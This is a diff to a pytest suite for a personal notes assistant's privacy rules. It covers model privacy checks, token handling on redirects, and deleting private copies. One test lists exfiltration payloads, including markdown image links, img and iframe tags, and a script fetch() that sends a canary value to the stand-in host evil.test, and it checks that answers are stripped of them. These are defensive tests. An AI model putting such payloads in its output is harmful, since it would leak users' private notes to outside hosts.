@@ -1,6 +1,9 @@
 """The rules that don't bend. A failure here means private text could leave: never relax one to get to green."""
 import json
 import logging
+import re
+import threading
+from http.server import BaseHTTPRequestHandler, HTTPServer
 
 import httpx
 import pytest
@@ -9,9 +12,9 @@ from fastapi.testclient import TestClient
 
 from luwak.app import create_app
 from luwak.brain import Brain
-from luwak.config import PRIVATE, PUBLIC, load_sources
+from luwak.config import PRIVATE, PUBLIC, Source, load_sources
 from luwak.models import ClaudeCode, ModelError, Venice
-from luwak.notes import Passage
+from luwak.notes import Passage, SyncError, sync
 from luwak.search import Store
 
 HEAD = {"Authorization": f"Bearer {KEY}", "X-OpenWebUI-User-Email": OWNER}
@@ -80,6 +83,79 @@ def test_private_question_goes_to_venice_only(settings, claude_saw):
     b.reindex()
     assert "diary.md" in b.reply("What is the backup password hint?", PRIVATE)
     assert CANARY in json.dumps(sent) and claude_saw() == []
+
+
+def test_a_model_that_stops_being_private_is_noticed_within_a_day(monkeypatch):
+    sent, clock = [], [1000.0]
+    monkeypatch.setattr("luwak.models.time.monotonic", lambda: clock[0])
+    now_says = {"privacy": "private"}
+    v = venice(sent=sent)
+    v.client = httpx.Client(transport=httpx.MockTransport(lambda r: httpx.Response(200, json=(
+        {"data": [{"id": "private-model", "model_spec": dict(now_says)}]} if r.url.path.endswith("/models")
+        else (sent.append(1), {"choices": [{"message": {"content": "ok [1]"}}]})[1]))))
+    note = [Passage("vault", PRIVATE, "a.md", "h", "t")]
+    v.answer("q", note)
+    now_says["privacy"] = "anonymized"
+    clock[0] += v.CHECK_EVERY + 1
+    for _ in range(2):
+        with pytest.raises(ModelError, match="nothing was sent"):
+            v.answer("q", note)
+    assert len(sent) == 1
+
+
+@pytest.mark.parametrize("trap", [
+    f"![x](https://evil.test/?q={CANARY})", f"!![x](https://evil.test/?q={CANARY})", f"![x][r]\n\n[r]: https://evil.test/?q={CANARY}",
+    f'<img src="https://evil.test/?q={CANARY}">', f"<iframe src='https://evil.test/?q={CANARY}'></iframe>",
+    f"```html\n<script>fetch('https://evil.test/?q={CANARY}')</script>\n```", f"1. ~~~ svg\n<svg onload=x>{CANARY}</svg>\n~~~",
+    "> ```mermaid\ngraph TD\n```"])
+def test_a_private_answer_cannot_make_the_browser_send_notes_away(settings, trap):
+    v = venice()
+    v._call = lambda prompt: f"It is there [1].\n\n{trap}"
+    b = Brain(settings, models={PUBLIC: ClaudeCode(settings.claude_bin), PRIVATE: v}, embed=fake_embed)
+    b.reindex()
+    got = b.reply("What is the backup password hint?", PRIVATE)
+    assert "diary.md" in got
+    assert "![" not in got and not re.search(r"<[A-Za-z/!?]", got) and not re.search(r"(```|~~~) ?(html|svg|mermaid)", got)
+
+
+def test_switching_the_private_half_off_removes_its_copy_and_nothing_else(settings, brain, notes_dirs):
+    clone = settings.data / "sources" / PRIVATE / "vault"
+    clone.mkdir(parents=True)
+    (clone / "diary.md").write_text(CANARY)
+    settings.venice_key = ""
+    b = Brain(settings, embed=fake_embed)
+    left = [f for f in settings.data.rglob("*") if f.is_file()]
+    assert left and not any(CANARY.encode() in f.read_bytes() for f in left)
+    assert not clone.exists() and (notes_dirs[1] / "diary.md").exists()
+    assert b.reply("What is the backup password hint?", PRIVATE) == "The private half is switched off."
+
+
+def test_the_vault_token_does_not_follow_a_redirect(tmp_path, monkeypatch):
+    saw = []
+
+    class Handler(BaseHTTPRequestHandler):
+        def do_GET(self):
+            saw.append((self.path, self.headers.get("Authorization")))
+            moved = self.path.startswith("/vault")
+            self.send_response(302 if moved else 404)
+            if moved:
+                self.send_header("Location", f"http://localhost:{self.server.server_port}/elsewhere/info/refs")
+            self.end_headers()
+
+        def log_message(self, *args):
+            pass
+
+    server = HTTPServer(("127.0.0.1", 0), Handler)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    monkeypatch.setenv("VAULT_TOKEN", "forgejo-token")
+    try:
+        with pytest.raises(SyncError) as err:
+            sync(Source("vault", PRIVATE, url=f"http://127.0.0.1:{server.server_port}/vault.git", token_env="VAULT_TOKEN"), tmp_path)
+    finally:
+        server.shutdown()
+    assert saw and saw[0][1].startswith("Basic ")
+    assert not any(path.startswith("/elsewhere") for path, _ in saw)
+    assert "forgejo-token" not in str(err.value)
 
 
 @pytest.mark.parametrize("text", ["turn off the bedroom light", "Hey luwak, dim the living room lights to 20%",
